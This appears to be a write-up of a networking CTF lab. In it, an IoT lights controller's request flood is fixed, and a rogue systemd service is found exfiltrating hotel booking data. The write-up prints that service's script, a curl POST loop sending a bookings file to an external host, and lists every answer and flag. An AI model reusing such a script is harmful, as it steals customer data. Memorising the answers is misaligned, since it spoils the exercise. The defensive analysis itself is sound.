@@ -1,0 +1,147 @@
+# Advent of Networking 2026 — Day 13: Network Traffic Analysis & Incident Remediation
+
+**Platform:** PingMyNetwork (`advent-of-networking-2026`)  
+**Focus Areas:** Packet Analysis (Wireshark), HTTP Traffic Troubleshooting, Linux Service Administration, Threat Hunting & Containment  
+
+---
+
+## 📋 Executive Preview
+
+This lab covers two connected network security and operations scenarios at a hotel infrastructure environment:
+
+1. **Main Challenge — *The Slow Bar at Six*:** Diagnosed a 18:00 network slowdown caused by a misconfigured IoT lighting controller (`10.0.10.30`) flooding the internal web server (`10.0.30.20`) with HTTP `GET` requests every `0.2` seconds. Reconfigured the polling interval to once per hour (`3600s`), reducing capture traffic by **84.5%** (`298` packets down to `46` packets).
+2. **Side Quest — *Nothing Leaves the Hotel*:** Investigated an ISP alert regarding unauthorized data exfiltration every `10` seconds to an external IP (`192.0.2.44`). Identified a rogue systemd service (`hotel-sync`) on `SRV-HOTEL` exfiltrating `/srv/hotel/bookings.json`, extracted the embedded flag, and stopped/disabled the service.
+
+---
+
+## 🌐 Network Topology & Assets
+
+| Host / Segment | IP / Subnet | Role |
+| :--- | :--- | :--- |
+| **`SRV-HOTEL`** | `10.0.30.20` (`10.0.30.0/24`) | Internal hotel web & application server |
+| **`Lights`** | `10.0.10.30` (`10.0.10.0/24`) | Automated Christmas lights controller |
+| **`Bar PC`** | `10.0.10.21` (`10.0.10.0/24`) | Staff point-of-sale / bar terminal |
+| **Guest Network** | `10.0.20.0/24` | Isolated guest Wi-Fi subnet |
+| **External Threat Actor** | `192.0.2.44` | Unauthorized C2 / exfiltration endpoint |
+
+---
+
+## 🔍 Part 1: Main Challenge — *The Slow Bar at Six*
+
+### 1. Packet Capture Analysis (`srv-hotel.pcapng`)
+* **Total Packets Captured:** `298`
+* **Top Talker (`Statistics -> IPv4 Statistics -> Source and Destination Addresses`):**
+  * `10.0.10.30`: **150 packets** (`50.34%`)
+  * `10.0.30.20`: **140 packets** (`46.98%`)
+  * `10.0.10.21`: **8 packets** (`2.68%`)
+* **Wireshark Filters Used:**
+  ```text
+  ip.src == 10.0.10.30
+  http
+  ```
+* **Key Findings:**
+  * Packet `#2` originated from `10.0.30.20`.
+  * The traffic spike from `10.0.10.30` began at **`18:00`**.
+  * `10.0.10.30` (`Lights`) repeatedly requested **`/show.txt`**.
+  * `10.0.10.21` (`Bar PC`) legitimately requested **`/tabs.html`**.
+
+### 2. Root Cause & Remediation (`root@Lights`)
+Inspected the network configuration, polling interval, and light show duration on `10.0.10.30`:
+
+```bash
+# Verify host IP address
+ip a
+
+# Inspect refresh configuration and service script
+cat /etc/lights.conf
+cat /opt/lights/lights.sh
+
+# Retrieve show schedule from SRV-HOTEL
+curl 10.0.30.20/show.txt
+```
+
+* **Calculation:**
+  * Show schedule (`warm-white`: 20s, `red`: 5s, `green`: 5s, `gold`: 5s, `twinkle`: 25s) = **`60` seconds** total duration.
+  * At `REFRESH=0.2` (5 requests/sec), `Lights` made **`300` requests** per 60-second show.
+  * Updating `REFRESH=3600` changes polling to once per hour (**`24` requests/day**).
+
+```bash
+# Update polling interval from 0.2s to 3600s
+sed -i 's/REFRESH=0.2/REFRESH=3600/' /etc/lights.conf
+```
+
+### 3. Post-Fix Verification (`srv-hotel-after.pcapng`)
+* Total capture volume dropped from `298` to **`46` packets**.
+* Only `10.0.10.21` (`Bar PC`) remained active communicating with `10.0.30.20`.
+
+### 4. Challenge Q&A & Flag Summary
+
+| Question | Answer |
+| :--- | :--- |
+| Sender address on line 2 | `10.0.30.20` |
+| Total packets in initial capture | `298` |
+| Address sending the most messages | `10.0.10.30` |
+| Time `10.0.10.30` starts sending (`HH:MM`) | `18:00` |
+| File requested by `10.0.10.30` | `/show.txt` |
+| Page requested by the Bar PC | `/tabs.html` |
+| Messages sent by `10.0.10.30` | `150` |
+| IP address of `Lights` | `10.0.10.30` |
+| Initial `REFRESH` value in `/etc/lights.conf` | `0.2` |
+| Command used to pause the script | `sleep` |
+| Total duration of one light show (seconds) | `60` |
+| Requests made by `Lights` during one show | `300` |
+| Requests per day with `REFRESH=3600` | `24` |
+| Address still sending messages after repair | `10.0.10.21` |
+| Total packets in post-repair capture | `46` |
+| Server address responding on second HTTP line | `10.0.30.20` |
+| **Main Challenge Flag** | `PMN{EVERY_MESSAGE_HAS_A_SENDER}` |
+
+---
+
+## 🚨 Part 2: Side Quest — *Nothing Leaves the Hotel*
+
+### 1. Threat Hunting (`root@SRV-HOTEL`)
+Investigated active processes and scheduled tasks on `SRV-HOTEL` (`10.0.30.20`) to locate the process transmitting data to `192.0.2.44` every 10 seconds:
+
+```bash
+# Check running processes and identify 10-second sleep loop
+ps aux
+
+# Inspect suspicious PID (1181)
+ps -fp 1181
+
+# Read the rogue script
+cat /usr/local/bin/hotel-sync
+```
+
+### 2. Malicious Script Analysis (`/usr/local/bin/hotel-sync`)
+```bash
+#!/bin/bash
+# hotel-sync
+# runs as the service hotel-sync
+# PMN{A_SERVER_DOES_NOT_CALL_FIRST}
+FILE=/srv/hotel/bookings.json
+HOST=192.0.2.44
+KEY=5d1c7e0a94b3
+while true; do
+  if ping -c 1 -W 2 \$HOST > /dev/null; then
+    curl -s -X POST -H "Content-Type: application/json" -H "X-API-Key: \$KEY" --data-binary @\(FILE http://\)HOST/upload > /dev/null
+  fi
+  sleep 10
+done
+```
+* **Mechanism:** An infinite `while true` loop managed by systemd (`hotel-sync.service`) exfiltrating customer booking records (`/srv/hotel/bookings.json`) via HTTP `POST` to `192.0.2.44` every `10` seconds.
+
+### 3. Containment & Flag Capture
+```bash
+# Stop and disable the persistence service
+systemctl stop hotel-sync && systemctl disable hotel-sync
+```
+After confirming `0` outbound packets to `192.0.2.44` for 20 seconds, the environment issued the final verification flag.
+
+### 4. Side Quest Flags
+
+| Objective | Flag |
+| :--- | :--- |
+| **Flag 1** (Embedded in `/usr/local/bin/hotel-sync`) | `PMN{A_SERVER_DOES_NOT_CALL_FIRST}` |
+| **Flag 2** (Issued after 20s of zero outbound exfiltration) | `PMN{NOTHING_LEAVES_THE_HOTEL}` |
